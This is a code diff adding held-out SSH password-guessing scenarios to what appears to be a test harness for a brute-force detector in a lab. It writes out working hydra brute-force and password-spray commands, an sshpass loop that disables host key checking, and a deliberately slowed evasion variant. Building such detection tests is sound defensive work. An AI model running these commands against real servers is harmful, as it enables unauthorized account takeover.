@@ -386,6 +386,49 @@ HOLDOUT_SQLI_SCENARIOS = [
     ),
 ]
 
+# SSH password guessing kept aside to check changes to the brute-force
+# detector: other thread counts, a password spray, the OpenSSH client instead
+# of hydra's libssh, and guessing slowed down on purpose.
+HOLDOUT_SSH_SCENARIOS = [
+    Scenario(
+        name="ssh_bruteforce_1_thread",
+        attck_ids="T1110.001",
+        command=f"hydra -l labuser -P /lab/passwords.txt -t 1 -I ssh://{VICTIM}",
+        description="Password guessing against SSH, 40 passwords, one connection at a time",
+    ),
+    Scenario(
+        name="ssh_password_spray",
+        attck_ids="T1110.003",
+        command=(
+            "printf 'admin\\nroot\\nlabuser\\noracle\\npostgres\\ndeploy\\nbackup\\ntest\\n' "
+            "> /tmp/users.txt && head -3 /lab/passwords.txt > /tmp/spray.txt && "
+            f"hydra -L /tmp/users.txt -P /tmp/spray.txt -t 4 -I ssh://{VICTIM}"
+        ),
+        description="Three common passwords tried against eight user names over SSH",
+    ),
+    Scenario(
+        name="ssh_guessing_openssh_client",
+        attck_ids="T1110.001",
+        command=(
+            "for p in $(head -20 /lab/passwords.txt); do "
+            'sshpass -p "$p" ssh -o StrictHostKeyChecking=no '
+            "-o UserKnownHostsFile=/dev/null -o LogLevel=ERROR "
+            f"labuser@{VICTIM} true; done; true"
+        ),
+        description="20 passwords tried with the OpenSSH client, one per connection",
+    ),
+    Scenario(
+        name="ssh_bruteforce_slow",
+        attck_ids="T1110.001",
+        command=(
+            "head -15 /lab/passwords.txt > /tmp/slow.txt && "
+            f"hydra -l labuser -P /tmp/slow.txt -c 7 -I ssh://{VICTIM}"
+        ),
+        description="15 passwords against SSH, waiting 7 seconds between attempts",
+        evasion="low and slow: fewer than 10 attempts a minute",
+    ),
+]
+
 # Checks automatic blocking (docs/RESPONSE.md): a scan with forged decoy
 # source addresses, which must never get those addresses blocked, then
 # attacks over real connections, which should get the attacker blocked.
@@ -422,15 +465,17 @@ SCENARIO_SETS = {
     "holdout": HOLDOUT_SCENARIOS,
     "holdout-web": HOLDOUT_WEB_SCENARIOS,
     "holdout-sqli": HOLDOUT_SQLI_SCENARIOS,
+    "holdout-ssh": HOLDOUT_SSH_SCENARIOS,
     "spoofing": SPOOFING_SCENARIOS,
 }
 
-# Which harmless look-alike searches the office client adds in each set.
+# Which harmless look-alikes (searches, SSH use) the office client adds in each set.
 SEARCH_SETS = {
     "standard": "standard",
     "holdout": "holdout",
     "holdout-web": "holdout",
     "holdout-sqli": "holdout-sqli",
+    "holdout-ssh": "holdout-ssh",
     "spoofing": "standard",
 }
 
